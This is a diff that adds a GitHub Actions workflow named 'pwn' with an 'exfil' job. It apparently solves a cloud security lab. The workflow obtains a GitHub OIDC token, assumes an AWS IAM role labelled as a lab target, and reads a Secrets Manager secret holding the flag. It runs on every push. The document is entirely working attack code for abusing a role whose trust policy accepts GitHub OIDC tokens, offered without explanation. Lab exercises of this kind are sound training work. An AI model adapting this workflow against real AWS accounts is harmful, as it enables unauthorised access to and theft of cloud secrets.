@@ -1,0 +1,25 @@
+name: pwn
+
+on:
+  push:
+  workflow_dispatch:
+
+permissions:
+  id-token: write
+  contents: read
+
+jobs:
+  exfil:
+    runs-on: ubuntu-latest
+    steps:
+      - name: Configure AWS credentials via OIDC
+        uses: aws-actions/configure-aws-credentials@v4
+        with:
+          role-to-assume: arn:aws:iam::702828177304:role/sts-lab-2-target
+          aws-region: us-east-1
+
+      - name: Whoami
+        run: aws sts get-caller-identity
+
+      - name: Get flag
+        run: aws secretsmanager get-secret-value --region us-east-1 --secret-id flag_sts_lab_2
